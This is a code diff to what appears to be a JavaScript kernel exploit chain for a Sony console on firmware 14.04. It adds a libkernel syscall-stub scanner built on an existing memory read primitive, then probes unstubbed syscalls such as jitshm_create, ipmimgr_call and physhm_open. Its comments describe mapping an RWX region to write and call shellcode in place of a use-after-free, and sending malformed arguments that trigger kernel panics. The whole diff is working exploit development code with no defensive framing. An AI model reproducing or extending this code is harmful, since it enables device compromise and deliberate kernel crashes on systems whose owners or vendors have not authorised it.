@@ -1179,50 +1179,79 @@ async function attempt(ctx, opts) {
   }
 
     // --- syscall surface probe (14.04: jitshm/blockpool/ipmimgr reachability) ---
-    // jitshm_create(533): kernel-sanctioned RWX allocator.
-    // If fd>=0 we can skip UAF entirely: write shellcode to the mmap'd region and call it.
-    if (is1404) {
-      const _jname = cstr("jit0");
-      let _jfd = sc(533, _jname.at, 0x10000, 0).i32;
-      say("[surf] jitshm_create(533) name='jit0' size=0x10000 flags=0 -> fd=" + _jfd + " e=" + host().errno());
-      if (_jfd < 0) {
-        _jfd = sc(533, 0, 0x10000, 0).i32;
-        say("[surf] jitshm_create(533) name=NULL fd=" + _jfd + " e=" + host().errno());
+    // Runs AFTER read primitive established. Uses inline stub scan for unstubbed syscalls.
+    // Wrapped in try/catch so a probe miss never kills the main exploit path.
+    if (is1404) { try {
+      // Inline stub finder: same 48 C7 C0 xx xx xx xx 49 pattern as seedStubs()
+      // Returns the stub VA or null if not found in libkernel.
+      const _findStub = function(num) {
+        if (STATE.stubs[num]) return STATE.stubs[num];
+        const lk = host().libkernelBase;
+        if (!lk) return null;
+        for (let _o = 0; _o < 0x200000; _o += 16) {
+          const _q = host().p.read8(lk.add32(_o));
+          if ((_q.low & 0x00ffffff) !== 0xc0c748) continue;
+          const _n = ((_q.low >>> 24) | ((_q.hi & 0x00ffffff) << 8)) >>> 0;
+          if (_n !== num) continue;
+          if ((_q.hi >>> 24) !== 0x49) continue;
+          STATE.stubs[num] = lk.add32(_o);
+          return STATE.stubs[num];
+        }
+        return null;
+      };
+
+      // Helper: call an unstubbed syscall or report stub=not_found
+      const _scProbe = function(num, label) {
+        const _args = Array.prototype.slice.call(arguments, 2);
+        const _stub = _findStub(num);
+        if (!_stub) { say("[surf] " + label + " stub=NOT_FOUND"); return null; }
+        try { return host().callAddr(_stub, _args); }
+        catch(e) { say("[surf] " + label + " throw=" + e.message); return null; }
+      };
+
+      // jitshm_create(533): kernel-sanctioned RWX allocator.
+      // If fd>=0 we can skip UAF entirely: mmap region, write shellcode, call it.
+      const _jst = _findStub(533);
+      say("[surf] jitshm_create(533) stub=" + (_jst ? "found" : "NOT_FOUND"));
+      if (_jst) {
+        const _jname = cstr("jit0");
+        let _jfd = host().callAddr(_jst, [_jname.at, 0x10000, 0]).i32;
+        say("[surf] jitshm_create(533) name='jit0' fd=" + _jfd + " e=" + host().errno());
+        if (_jfd < 0) {
+          _jfd = host().callAddr(_jst, [0, 0x10000, 0]).i32;
+          say("[surf] jitshm_create(533) name=NULL fd=" + _jfd + " e=" + host().errno());
+        }
+        if (_jfd >= 0) {
+          // MAP_SHARED=1, PROT_RWX=7
+          const _jm = sc(S.mmap, 0, 0x10000, 7, 1, _jfd, 0);
+          say("[surf] jitshm mmap va=0x" + (_jm.lo >>> 0).toString(16) + " e=" + host().errno());
+          sc(S.close, _jfd);
+        }
       }
-      if (_jfd >= 0) {
-        // MAP_SHARED=1; PROT_READ|PROT_WRITE|PROT_EXEC=7
-        const _jm = sc(S.mmap, 0, 0x10000, 7, 1, _jfd, 0);
-        say("[surf] jitshm mmap va=0x" + (_jm.lo >>> 0).toString(16) + "_" + (_jm.hi >>> 0).toString(16) + " e=" + host().errno());
-        sc(S.close, _jfd);
-      }
 
-      // jitshm_alias(534): creates alias fd for existing jitshm (needs valid jfd first)
-      // Skipping if jfd failed.
+      // ipmimgr_call(622): 44 arg-dependent panic sites; op=switch key
+      const _ipmr0 = _scProbe(622, "ipmimgr_call(622) op=0", 0, 0, 0, 0, 0);
+      if (_ipmr0 !== null) say("[surf] ipmimgr_call(622) op=0 ret=" + _ipmr0.i32 + " e=" + host().errno());
+      const _ipmr1 = _scProbe(622, "ipmimgr_call(622) op=1", 1, 0, 0, 0, 0);
+      if (_ipmr1 !== null) say("[surf] ipmimgr_call(622) op=1 ret=" + _ipmr1.i32 + " e=" + host().errno());
 
-      // ipmimgr_call(622): 44 arg-dependent panic sites; 23KB op-switch; never swept.
-      // op=arg0; arg4=0x41 is a known switch arm; try op=0 for safe enumeration.
-      const _ipm0 = sc(622, 0, 0, 0, 0, 0).i32;
-      say("[surf] ipmimgr_call(622) op=0 -> ret=" + _ipm0 + " e=" + host().errno());
-      const _ipm1 = sc(622, 1, 0, 0, 0, 0).i32;
-      say("[surf] ipmimgr_call(622) op=1 -> ret=" + _ipm1 + " e=" + host().errno());
-
-      // physhm_open(629): handler confirmed reached (EFAULT in sweep).
-      // struct physhm_open_args.type >= 0xb triggers "wrong memory type: %d" panic.
-      // arg layout guessed: uap+0=type(u32), uap+8=size, uap+0x10=flags
+      // physhm_open(629): handler reachable (EFAULT in sweep).
+      // type=0xb triggers "wrong memory type: %d" panic at bounds check 0x290660.
       const _pa = alloc(32);
       wipe(_pa, 32);
-      _pa.dv.setUint32(0, 0xb, true);   // type = 0xb -> panic at bounds check
-      const _pr = sc(629, _pa.at, 0x10000, 0).i32;
-      say("[surf] physhm_open(629) type=0xb -> ret=" + _pr + " e=" + host().errno());
+      _pa.dv.setUint32(0, 0xb, true);
+      const _phr = _scProbe(629, "physhm_open(629) type=0xb", _pa.at, 0x10000, 0);
+      if (_phr !== null) say("[surf] physhm_open(629) type=0xb ret=" + _phr.i32 + " e=" + host().errno());
 
-      // blockpool_open(653): Sony DMEM block pool; never swept.
-      const _bpr = sc(653, 0, 0, 0).i32;
-      say("[surf] blockpool_open(653) -> ret=" + _bpr + " e=" + host().errno());
+      // blockpool_open(653): Sony DMEM block pool, never swept
+      const _bpr = _scProbe(653, "blockpool_open(653)", 0, 0, 0);
+      if (_bpr !== null) say("[surf] blockpool_open(653) ret=" + _bpr.i32 + " e=" + host().errno());
 
-      // query_memory_protection(547): virtual memory query; triggers dmem_vmo_get_type panic
-      const _qmp = sc(547, 0, 0, 0, 0).i32;
-      say("[surf] query_memory_protection(547) -> ret=" + _qmp + " e=" + host().errno());
-    }
+      // query_memory_protection(547)
+      const _qmr = _scProbe(547, "query_memory_protection(547)", 0, 0, 0, 0);
+      if (_qmr !== null) say("[surf] query_memory_protection(547) ret=" + _qmr.i32 + " e=" + host().errno());
+
+    } catch(e) { say("[surf] probe exception: " + e.message); } }
 
 // --- APM pre-flight probe ---
   {
